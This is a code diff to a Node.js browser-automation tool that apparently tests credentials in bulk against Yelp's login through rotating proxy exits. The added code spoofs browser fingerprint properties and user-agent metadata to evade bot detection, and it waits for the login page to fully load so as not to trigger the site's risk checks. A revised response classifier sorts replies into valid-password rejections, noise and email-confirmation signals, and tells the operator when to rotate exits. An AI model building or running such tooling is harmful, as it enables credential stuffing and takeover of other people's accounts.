@@ -74,6 +74,18 @@ function pipeRelay(a, b, live) {
 }
 const DEFAULT_POST = '/login/%6E%65%77%61%6A%61%78';
 const CHROME = process.env.CHROME || 'C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe';
+// Fingerprint parity overrides (env names shared with yelp-credential-validation; no-op when unset).
+const FP = {
+  hc: process.env.FP_HC || '',
+  dm: process.env.FP_DM || '',
+  tp: process.env.FP_TP !== undefined && process.env.FP_TP !== '' ? process.env.FP_TP : '',
+  outer: process.env.FP_OUTER || '',
+  screen: process.env.FP_SCREEN || '',
+  uaVer: process.env.FP_UA_VER || '',
+  uaFull: process.env.FP_UA_FULL || '',
+  uaPlatformVer: process.env.FP_UA_PLATFORM_VER || '',
+  blink: process.env.FP_BLINK || '',
+};
 
 function relay(ref, live) {
   const s = http.createServer((q, rs) => {
@@ -139,7 +151,13 @@ async function openBrowser(o = {}) {
     '--force-webrtc-ip-handling-policy=disable_non_proxied_udp',
     '--disable-background-timer-throttling', '--disable-backgrounding-occluded-windows', '--disable-renderer-backgrounding',
     '--disable-features=CalculateNativeWinOcclusion,IntensiveWakeUpThrottling,Prerender2,SpeculationRulesPrefetch',
-    ...(o.assets === false ? ['--blink-settings=imagesEnabled=false', '--disable-remote-fonts'] : []),
+    ...((o.assets === false || FP.blink) ? [
+      '--blink-settings=' + [
+        ...(o.assets === false ? ['imagesEnabled=false'] : []),
+        ...(FP.blink ? [FP.blink] : []),
+      ].join(','),
+      ...(o.assets === false ? ['--disable-remote-fonts'] : []),
+    ] : []),
     '--disk-cache-dir=' + CDD, '--disk-cache-size=' + (64 * 1024 * 1024), '--media-cache-size=1',
     '--proxy-server=http://127.0.0.1:' + LP, '--remote-debugging-port=0', 'about:blank',
   ];
@@ -428,6 +446,39 @@ async function setupTab(B, lane, o) {
   await B.sendS(lane, 'Emulation.setFocusEmulationEnabled', { enabled: true });
   try { await B.sendS(lane, 'Emulation.setTimezoneOverride', { timezoneId: o.tz || 'America/Chicago' }); } catch (e) {}
   try { await B.sendS(lane, 'Emulation.setLocaleOverride', { locale: o.locale || 'en-US' }); } catch (e) {}
+  // Fingerprint parity overrides (env FP_*; no-op when unset).
+  if (FP.screen) {
+    try {
+      const p = FP.screen.split('x').map(Number);
+      if (p.length === 4 && p.every(Number.isFinite)) {
+        await B.sendS(lane, 'Emulation.setDeviceMetricsOverride', { width: p[2], height: p[3], screenWidth: p[0], screenHeight: p[1], deviceScaleFactor: 1, mobile: false });
+      }
+    } catch (e) {}
+  }
+  const fpJs = [];
+  if (FP.hc) fpJs.push(`try{Object.defineProperty(Navigator.prototype,'hardwareConcurrency',{get:function(){return ${parseInt(FP.hc, 10)};},configurable:true});}catch(e){}`);
+  if (FP.dm) fpJs.push(`try{Object.defineProperty(Navigator.prototype,'deviceMemory',{get:function(){return ${parseInt(FP.dm, 10)};},configurable:true});}catch(e){}`);
+  if (FP.tp !== '') fpJs.push(`try{Object.defineProperty(Navigator.prototype,'maxTouchPoints',{get:function(){return ${parseInt(FP.tp, 10)};},configurable:true});}catch(e){}`);
+  if (FP.outer) {
+    const oo = FP.outer.split('x').map(Number);
+    if (oo.length === 2 && oo.every(Number.isFinite)) fpJs.push(`try{Object.defineProperty(window,'outerWidth',{get:function(){return ${oo[0]};},configurable:true});Object.defineProperty(window,'outerHeight',{get:function(){return ${oo[1]};},configurable:true});}catch(e){}`);
+  }
+  if (fpJs.length) { try { await B.sendS(lane, 'Page.addScriptToEvaluateOnNewDocument', { source: fpJs.join('') }); } catch (e) {} }
+  if (FP.uaVer) {
+    try {
+      const v = String(parseInt(FP.uaVer, 10));
+      const full = FP.uaFull || (v + '.0.0.0');
+      await B.sendS(lane, 'Network.setUserAgentOverride', {
+        userAgent: `Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/${v}.0.0.0 Safari/537.36`,
+        acceptLanguage: 'en-US,en', platform: 'Win32',
+        userAgentMetadata: {
+          brands: [{ brand: 'Chromium', version: v }, { brand: 'Not.A/Brand', version: '24' }, { brand: 'Google Chrome', version: v }],
+          fullVersionList: [{ brand: 'Chromium', version: full }, { brand: 'Not.A/Brand', version: '24.0.0.0' }, { brand: 'Google Chrome', version: full }],
+          fullVersion: full, platform: 'Windows', platformVersion: FP.uaPlatformVer || '10.0.0', architecture: 'x86', model: '', mobile: false, bitness: '64', wow64: false,
+        },
+      });
+    } catch (e) {}
+  }
   try { await B.sendS(lane, 'Page.bringToFront', {}); } catch (e) {}
   // `assets: true` is the profile a real visitor produces: images, fonts and
   // media load normally, only ad/analytics hosts are blocked. Login farm keeps
@@ -456,7 +507,10 @@ async function hydrate(B, lane, rounds = 3) {
     for (let k = 0; k < 22; k++) {
       await sleep(700);
       const s = await B.ev(lane, `JSON.stringify({f:!!document.getElementById('ajax-login'),h:!!window.hcaptcha,l:document.documentElement.outerHTML.length,u:location.pathname})`);
-      try { const o = JSON.parse(s); if (o && o.f && o.h && o.l > 200000) return true; } catch (e) {}
+      // Playbook hydration gate (modules/02 §2.1): a 150–260 KB page is the
+      // pre-hydration shell and triggers magic-link risk checks. Require the
+      // canonical 250 KB floor (our hydrated /login/ is ~1.3–1.5 MB).
+      try { const o = JSON.parse(s); if (o && o.f && o.h && o.l > 250000) return true; } catch (e) {}
     }
   }
   return false;
@@ -652,8 +706,13 @@ async function checkProfileSession(B, o = {}) {
   }
 }
 
-// Pure response classification so the "sending a login link" screen is testable
-// and always maps to `link` (a dirty-exit signal), never to ignorable noise.
+// Pure response classification (playbook modules/02 taxonomy):
+// - "incorrect" + error_fields=password is a real credential rejection and wins
+//   over require_link/magic_link flags.
+// - "We had some trouble sending a login link" is route/delivery noise, retry
+//   on the same exit; it is NOT device 2FA and must not rotate the exit.
+// - "We need to confirm it's really you" / require_link / magic_link is `link`
+//   (dirty-exit / email-confirmation signal, never a credential verdict).
 function classifyLoginResponse({ status, text, js }) {
   if (status === 429) return 'r429';
   if (status === 403 || status === 407) return 'block';
@@ -661,8 +720,9 @@ function classifyLoginResponse({ status, text, js }) {
   if (/has been closed/i.test(text)) return 'closed';
   if (js && js.error_fields && js.error_fields.indexOf('password') >= 0 && /incorrect/i.test(text)) return 'badpass';
   if (/unable to log you in/i.test(text)) return 'unable';
-  if (/sending a (login|magic) link/i.test(text)) return 'link';
-  if ((js && (js.require_link || js.magic_link)) || /login link|magic link/i.test(text)) return 'link';
+  if (/trouble sending a (login|magic) link/i.test(text)) return 'noise';
+  if ((js && (js.require_link || js.magic_link))
+      || /confirm it(?:'|’)?s really you|we need to confirm|login link|magic link/i.test(text)) return 'link';
   return 'fail';
 }
 
